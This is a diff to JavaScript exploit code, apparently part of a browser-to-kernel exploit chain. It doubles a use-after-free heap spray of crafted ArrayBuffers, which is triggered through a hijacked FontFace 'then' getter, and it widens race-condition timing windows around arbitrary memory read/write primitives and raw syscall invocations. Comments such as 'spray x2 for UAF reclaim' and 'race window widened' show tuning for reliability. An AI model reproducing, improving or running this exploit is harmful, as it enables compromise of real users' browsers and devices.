@@ -60,7 +60,7 @@ function hx(u8,off,n){ var s=""; for(var i=0;i<n&&off+i<u8.length;i++){ var b=u8
 var ctx=null, armed=false, pool=[], fam="", fired=0, mode=0, craftT=0n, craftCap=1;
 var srcView=null;
 function swarm(){
-  for(var s=11;s<=15;s++){ ctx.font=s+"px "+fam; ctx.measureText("a"); var cnt=(s===15?128:64); for(var k=0;k<cnt;k++){ var ab=new ArrayBuffer(896); if(mode===2){ var v=new DataView(ab); v.setBigUint64(192,craftT,true); v.setUint32(200,craftCap,true); v.setUint32(204,0,true);} pool.push(ab); } }
+  for(var s=11;s<=15;s++){ ctx.font=s+"px "+fam; ctx.measureText("a"); var cnt=(s===15?256:128); /* spray x2 for UAF reclaim (was 128:64) */ for(var k=0;k<cnt;k++){ var ab=new ArrayBuffer(896); if(mode===2){ var v=new DataView(ab); v.setBigUint64(192,craftT,true); v.setUint32(200,craftCap,true); v.setUint32(204,0,true);} pool.push(ab); } }
 }
 function installThen(proto){ Object.defineProperty(proto,"then",{configurable:true,get:function(){ fired++; if(!armed) return undefined; armed=false; try{swarm();}catch(e){plog("X1408S-SWARM-ERR",String(e));} return undefined; }}); }
 installThen(FontFace.prototype);
@@ -1020,14 +1020,14 @@ function run(){
                     var wHold=rig1.rpc("fire",s1Lo,s1Hi);
                     var dl=Date.now()+1000;
                     while((RW.read32(FLG2)>>>0)!==1 && Date.now()<dl){}
-                    busyWait(0.4);
+                    busyWait(0.6); /* race settle (was 0.4) */
                     var pfires=[];
                     for(var fi=0; fi<pn; fi++){
                       RW.write64(parkRigs[fi].rig.F,0xdeadbeefn);
                       pfires.push(parkRigs[fi].rig.rpc("fire",parkRigs[fi].sLo,parkRigs[fi].sHi));
                     }
-                    var yEnd=Date.now()+12, yN=0;
-                    while(Date.now()<yEnd && yN<240){
+                    var yEnd=Date.now()+18, yN=0; /* race window widened (was +12) */
+                    while(Date.now()<yEnd && yN<360){ /* was 240 */
                       doSys(331,0n,0n,0n,0n,0n,pg398++); yN++;
                     }
                     var t2s=Date.now();
